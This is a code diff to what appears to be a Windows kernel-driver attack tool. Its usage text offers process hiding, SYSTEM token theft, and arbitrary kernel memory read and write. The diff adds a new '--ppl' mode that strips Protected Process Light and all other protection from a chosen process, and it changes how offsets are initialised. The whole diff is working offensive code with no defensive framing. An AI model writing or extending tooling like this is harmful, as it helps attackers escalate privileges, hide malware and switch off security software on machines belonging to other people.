@@ -9,7 +9,7 @@ int main(int argc, char** argv) {
 
     kerneloffsets offsets = { 0 };
 
-    if (!initoffset(offsets)) {
+    if (!initoffset(offsets, false)) {
         printf("offsets init failed, likely missing the attached dlls.\n");
         return 1;
     }
@@ -34,6 +34,7 @@ int main(int argc, char** argv) {
         printf("--unhide pid. will fix a process hidden before. need to this before you end this process.\n");
         printf("--upgrade pid. gives u system token\n");
         printf("--upaddr address. gives u system token. req if you already hid the process. Take the token printed after hiding. \n");
+        printf("--ppl pid. removes ppl and all protection from a process\n");
         printf("--read address. reads an address. \n");
         printf("--write address value. what do u think.\n");
         driver.CleanUp();
@@ -44,7 +45,10 @@ int main(int argc, char** argv) {
 
     string mode = argv[1];
     if (mode == "dummy") {
+        
         HANDLE getthreadHandle = createdummyThread();
+        initoffset(offsets, true);
+
         Sleep(500);
         DWORD tid = GetThreadId(getthreadHandle);
         if (getthreadHandle == (HANDLE)-1)
@@ -115,6 +119,10 @@ int main(int argc, char** argv) {
         UINT64 val = stoull(argv[3], nullptr, 16);
         driver.Write(addr, val);
         printf("[+] Wrote %llx to %llx\n", val, addr);
+    }
+    else if (mode == "ppl") {
+        UINT64 pid = stoi(argv[2]);
+        removeppl(driver, pid, offsets);
     }
 
     driver.CleanUp();
